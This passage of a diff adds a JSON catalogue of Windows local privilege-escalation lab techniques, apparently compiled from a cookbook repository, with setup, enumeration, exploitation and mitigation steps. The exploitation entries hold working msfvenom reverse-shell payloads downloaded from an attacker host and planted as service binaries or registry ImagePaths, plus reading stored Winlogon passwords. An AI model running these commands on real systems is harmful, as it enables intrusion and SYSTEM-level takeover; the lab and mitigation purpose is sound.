+        "icacls \"C:\\Program Files\\Vulnerable Service1\" /grant BUILTIN\\Users:W",
+        "New-Service -Name \"Vulnerable Service 1\" -BinaryPathName \"C:\\Program Files\\Vulnerable Service1\\Service 1.exe\" -DisplayName \"Vuln Service 1\" -Description \"My Custom Vulnerable Service 1\" -StartupType Automatic",
+        "cmd.exe /c 'sc sdset \"Vulnerable Service 1\" D:(A;;CCLCSWRPWPDTLOCRRC;;;SY)(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)(A;;CCLCSWLOCRRC;;;AU)(A;;CCLCSWRPWPDTLOCRRC;;;PU)(A;;RPWP;;;BU)'",
+        "Remove-Service -Name \"Vulnerable Service 1\"",
+        ".\\UnquotedServicePath.ps1",
+        "Remove-Service -Name \"Vulnerable Service 1\"",
+        "wmic service get name,pathname,displayname,startmode | findstr /i auto | findstr /i /v \"C:\\Windows\\\\\" | findstr /i /v \"\"\"",
+        "Get-CimInstance Win32_Service |\nWhere-Object {\n    $_.StartMode -eq \"Auto\" -and\n    $_.PathName -notmatch \"^C:\\\\Windows\\\\\" -and\n    $_.PathName -notmatch \"'\"\n} |\nSelect-Object Name, DisplayName, StartMode, PathName",
+        "sc qc \"Vulnerable Service 1\"",
+        "icacls \"C:\\Program Files\\Vulnerable Service1\"",
+        "SharpUp.exe audit UnquotedServicePath",
+        "sc query \"Vulnerable Service 1\"",
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > Service.exe",
+        "iwr -Uri http://<ip>:<port>/Service.exe -Outfile \"C:\\Program Files\\Vulnerable Service1\\Service.exe\"",
+        "sc stop \"Vulnerable Service 1\"",
+        "sc start \"Vulnerable Service 1\""
+      ],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+    },
+    {
+      "id": "weak-service-binary-permissions",
+      "name": "Weak Service Binary Permissions",
+      "category": "Service / Binary ACL",
+      "severity": "High",
+      "privilege": "Local SYSTEM (via service binary overwrite)",
+      "requiresAdmin": true,
+      "restartRequired": false,
+      "documented": true,
+      "note": "Notes/WeakServiceBinaryPermissions.md",
+      "description": "Weak Service Binary Permissions indicate a vulnerability due to insufficient permissions on service executables. This vulnerability can be exploited by an adversary to modify the service executable, granting unauthorized access or potentially elevating system privileges.",
+      "setupScript": "Lab-Setup-Scripts/WeakServiceBinaryPermissions.ps1",
+      "fixedScript": "",
+      "setup": [
+        "Run Lab-Setup-Scripts/WeakServiceBinaryPermissions.ps1 (creates C:\\Program Files\\CustomSrv2, copies Service2.exe, grants BUILTIN\\Users Modify on the exe, installs the service, sets the DACL)"
+      ],
+      "enumeration": [
+        "icacls \"C:\\Program Files\\CustomSrv2\\Service2.exe\"",
+        "sc qc \"Vulnerable Service 2\"",
+        "sc query \"Vulnerable Service 2\"",
+        "SharpUp.exe audit ModifiableServiceBinaries"
+      ],
+      "exploitation": [
+        "sc stop \"Vulnerable Service 2\"",
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > Service2.exe",
+        "iwr -Uri http://<ip>:<port>/Service2.exe -Outfile C:\\Program Files\\CustomSrv2\\Service2.exe",
+        "sc start \"Vulnerable Service 2\""
+      ],
+      "mitigation": "Remove BUILTIN\\Users modify permission from service binaries; icacls /remove:g; audit binary ACLs.",
+      "references": [],
+      "noteCodeBlocks": [
+        "mkdir \"C:\\Program Files\\CustomSrv2\\\"",
+        "icacls \"C:\\Program Files\\CustomSrv2\\Service2.exe\" /grant BUILTIN\\Users:M",
+        "New-Service -Name \"Vulnerable Service 2\" -BinaryPathName \"C:\\Program Files\\CustomSrv2\\Service2.exe\" -DisplayName \"Vuln Service 2\" -Description \"My Custom Vulnerable Service 2\" -StartupType Automatic",
+        "cmd.exe /c 'sc sdset \"Vulnerable Service 2\" D:(A;;CCLCSWRPWPDTLOCRRC;;;SY)(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)(A;;CCLCSWLOCRRC;;;AU)(A;;CCLCSWRPWPDTLOCRRC;;;PU)(A;;RPWP;;;BU)'",
+        "Remove-Service -Name \"Vulnerable Service 2\"",
+        ".\\WeakServiceBinaryPermissions.ps1",
+        "Remove-Service -Name \"Vulnerable Service 2\"",
+        "icacls \"C:\\Program Files\\CustomSrv2\\Service2.exe\"",
+        "sc qc \"Vulnerable Service 2\"",
+        "sc query \"Vulnerable Service 2\"",
+        "SharpUp.exe audit ModifiableServiceBinaries",
+        "sc stop \"Vulnerable Service 2\"",
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > Service2.exe",
+        "iwr -Uri http://<ip>:<port>/Service2.exe -Outfile C:\\Program Files\\CustomSrv2\\Service2.exe",
+        "sc start \"Vulnerable Service 2\"",
+        "icacls \"C:\\Program Files\\CustomSrv2\\Service2.exe\" /remove:g BUILTIN\\Users:(M)"
+      ],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+    },
+    {
+      "id": "weak-service-permissions",
+      "name": "Weak Service Permissions",
+      "category": "Service / DACL",
+      "severity": "High",
+      "privilege": "Local SYSTEM (via service binary path change)",
+      "requiresAdmin": true,
+      "restartRequired": false,
+      "documented": true,
+      "note": "Notes/WeakServicePermissions.md",
+      "description": "Weak Service Permissions\" on Windows indicate insufficient or incorrect permissions within services. Exploiting this vulnerability enables attackers to gain unauthorized access or elevated privileges by manipulating a service's configuration.",
+      "setupScript": "Lab-Setup-Scripts/WeakServicePermissions.ps1",
+      "fixedScript": "",
+      "setup": [
+        "Run Lab-Setup-Scripts/WeakServicePermissions.ps1 (creates C:\\Program Files\\CustomSrv3, copies Service3.exe, installs the service, grants BUILTIN\\Users write-DAC via the service SDDL)"
+      ],
+      "enumeration": [
+        "SharpUp.exe audit ModifiableServices",
+        "sc qc \"Vulnerable Service 3\""
+      ],
+      "exploitation": [
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > nikos.exe",
+        "mkdir C:\\TempFolder",
+        "iwr -Uri http://<ip>:<port>/nikos.exe -Outfile C:\\TempFolder\\nikos.exe",
+        "sc config \"Vulnerable Service 3\" binPath= C:\\TempFolder\\nikos.exe",
+        "sc qc \"Vulnerable Service 3\"",
+        "sc stop \"Vulnerable Service 3\"",
+        "sc start \"Vulnerable Service 3\""
+      ],
+      "mitigation": "Reset service DACLs to the default System/Admin/AU/SU ACEs; audit service permissions; avoid writable service configuration.",
+      "references": [],
+      "noteCodeBlocks": [
+        "mkdir \"C:\\Program Files\\CustomSrv3\\\"",
+        "New-Service -Name \"Vulnerable Service 3\" -BinaryPathName \"C:\\Program Files\\CustomSrv3\\Service3.exe\" -DisplayName \"Vuln Service 3\" -Description \"My Custom Vulnerable Service 3\" -StartupType Automatic",
+        "cmd.exe /c 'sc sdset \"Vulnerable Service 3\" D:(A;;CCLCSWRPWPDTLOCRRC;;;SY)(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)(A;;CCLCSWLOCRRC;;;AU)(A;;CCLCSWRPWPDTLOCRRC;;;PU)(A;;DCRPWP;;;BU)'",
+        "Remove-Service -Name \"Vulnerable Service 3\"",
+        ".\\WeakServicePermissions.ps1",
+        "Remove-Service -Name \"Vulnerable Service 3\"",
+        "SharpUp.exe audit ModifiableServices",
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > nikos.exe",
+        "mkdir C:\\TempFolder",
+        "iwr -Uri http://<ip>:<port>/nikos.exe -Outfile C:\\TempFolder\\nikos.exe",
+        "sc config \"Vulnerable Service 3\" binPath= C:\\TempFolder\\nikos.exe",
+        "sc qc \"Vulnerable Service 3\"",
+        "sc stop \"Vulnerable Service 3\"",
+        "sc start \"Vulnerable Service 3\"",
+        "sc sdset \"Vulnerable Service 3\" D:(A;;CCLCSWRPWPDTLOCRRC;;;SY)(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)(A;;CCLCSWLOCRRC;;;IU)(A;;CCLCSWLOCRRC;;;SU)"
+      ],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+    },
+    {
+      "id": "weak-registry-permissions",
+      "name": "Weak Registry Permissions",
+      "category": "Service / Registry ACL",
+      "severity": "High",
+      "privilege": "Local SYSTEM (via service ImagePath change)",
+      "requiresAdmin": true,
+      "restartRequired": false,
+      "documented": true,
+      "note": "Notes/WeakRegistryPermissions.md",
+      "description": "Weak registry permissions represent a vulnerability within the Windows registry resulting from misconfigured access controls. This issue involves specific registry keys or entries having permissions that permit unauthorized users to manipulate or access crucial system configurations. This vulnerability can be exploited by attackers who inject malicious code into registry keys, thus obtaining unauthorized privileged access.",
+      "setupScript": "Lab-Setup-Scripts/WeakRegistryPermissions.ps1",
+      "fixedScript": "",
+      "setup": [
+        "Run Lab-Setup-Scripts/WeakRegistryPermissions.ps1 (creates C:\\Program Files\\CustomSrv4, copies Service4.exe, installs the service, grants BUILTIN\\Users FullControl on the service registry key)"
+      ],
+      "enumeration": [
+        "Get-Acl -Path \"HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\" | fl",
+        "reg query \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\"",
+        "SharpUp.exe audit ModifiableServiceRegistryKeys"
+      ],
+      "exploitation": [
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > Service4.exe",
+        "iwr -Uri http://<ip>:<port>/Service4.exe -Outfile C:\\Windows\\Tasks\\Service4.exe",
+        "reg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\" /t REG_EXPAND_SZ /v ImagePath /d \"C:\\Windows\\Tasks\\Service4.exe\" /f",
+        "sc start \"Vulnerable Service 4\""
+      ],
+      "mitigation": "Remove Users FullControl from service registry keys; use deny ACEs where appropriate; audit service registry ACLs.",
+      "references": [],
+      "noteCodeBlocks": [
+        "mkdir \"C:\\Program Files\\CustomSrv4\\\"",
+        "New-Service -Name \"Vulnerable Service 4\" -BinaryPathName \"C:\\Program Files\\CustomSrv4\\Service4.exe\" -DisplayName \"Vuln Service 4\" -Description \"My Custom Vulnerable Service 4\" -StartupType Automatic",
+        "cmd.exe /c 'sc sdset \"Vulnerable Service 4\" D:(A;;CCLCSWRPWPDTLOCRRC;;;SY)(A;;CCDCLCSWRPWPDTLOCRSDRCWDWO;;;BA)(A;;CCLCSWLOCRRC;;;AU)(A;;CCLCSWRPWPDTLOCRRC;;;PU)(A;;RPWP;;;BU)'",
+        ".\\WeakRegistryPermissions.ps1",
+        "Get-Acl -Path \"HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\" | fl",
+        "reg query \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\"",
+        "SharpUp.exe audit ModifiableServiceRegistryKeys",
+        "msfvenom -p windows/x64/shell_reverse_tcp LHOST=eth0 LPORT=1234 -f exe > Service4.exe",
+        "iwr -Uri http://<ip>:<port>/Service4.exe -Outfile C:\\Windows\\Tasks\\Service4.exe",
+        "reg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\" /t REG_EXPAND_SZ /v ImagePath /d \"C:\\Windows\\Tasks\\Service4.exe\" /f",
+        "sc start \"Vulnerable Service 4\"",
+        "# Define the registry key path\n$regKey = \"HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Vulnerable Service 4\"\n\n# Get the current ACL (Access Control List) for the registry key\n$acl = Get-Acl -Path $regKey\n\n# Specify the account and access rights to be removed\n$account = \"BUILTIN\\Users\"\n$accessRights = [System.Security.AccessControl.RegistryRights]::FullControl\n\n# Create a new access rule to remove FullControl\n$accessRule = New-Object System.Security.AccessControl.RegistryAccessRule($account, $accessRights, \"Deny\")\n\n# Remove the access rule from the ACL\n$acl.RemoveAccessRule($accessRule)\n\n# Set the modified ACL back to the registry key\nSet-Acl -Path $regKey -AclObject $acl"
+      ],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+    },
+    {
+      "id": "stored-credentials-winlogon",
+      "name": "Stored Credentials (Winlogon) [additional script]",
+      "category": "Credential / AutoLogon",
+      "severity": "High",
+      "privilege": "Stored auto-logon credentials",
+      "requiresAdmin": true,
+      "restartRequired": true,
+      "documented": false,
+      "note": "",
+      "description": "Not documented in the README. The script configures Winlogon AutoAdminLogon with DefaultUserName/DefaultPassword/DefaultDomainName and restarts the host.",
+      "setupScript": "Lab-Setup-Scripts/StoredCredentialsWinlogon.ps1",
+      "fixedScript": "fixed/StoredCredentialsWinlogon.ps1",
+      "setup": [
+        "Run fixed/StoredCredentialsWinlogon.ps1 (prompts for password; use -NoRestart to avoid reboot)"
+      ],
+      "enumeration": [
+        "reg query HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon /v AutoAdminLogon",
+        "reg query HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon /v DefaultUserName",
+        "reg query HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon /v DefaultDomainName"
+      ],
+      "exploitation": [
+        "Read DefaultPassword from the Winlogon key (or rely on the auto-logon session) and use the credentials"
+      ],
+      "mitigation": "Remove AutoAdminLogon/DefaultPassword/DefaultUserName; use LAPS or a privileged access workstation; audit auto-logon configuration.",
+      "references": [],
+      "noteCodeBlocks": [],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook"
+    },
+    {
+      "id": "dll-hijacking",
+      "name": "DLL Hijacking [image-only / incomplete]",
+      "category": "Persistence / DLL hijacking",
+      "severity": "High",
+      "privilege": "Unknown (manual review required)",
+      "requiresAdmin": false,
+      "restartRequired": false,
+      "documented": false,
+      "note": "",
+      "description": "Pictures/Dll-Hijacking-Manual-Setup*.png exist, but there is no Notes/DllHijacking.md and no lab setup script. This is a documentation gap, not a verified procedure.",
+      "setupScript": "",
+      "fixedScript": "",
+      "setup": [],
+      "enumeration": [],
+      "exploitation": [],
+      "mitigation": "Manual review required; do not treat image-only screenshots as a complete procedure.",
+      "references": [],
+      "noteCodeBlocks": [],
+      "sourceRoot": "/root/privTokenCompile/Windows-Local-Privilege-Escalation-Cookbook",
+      "resources": [
+        "Pictures/Dll-Hijacking-Manual-Setup.png",
+        "Pictures/Dll-Hijacking-Manual-Setup-2.png"
+      ]
+    }
+  ]
+}
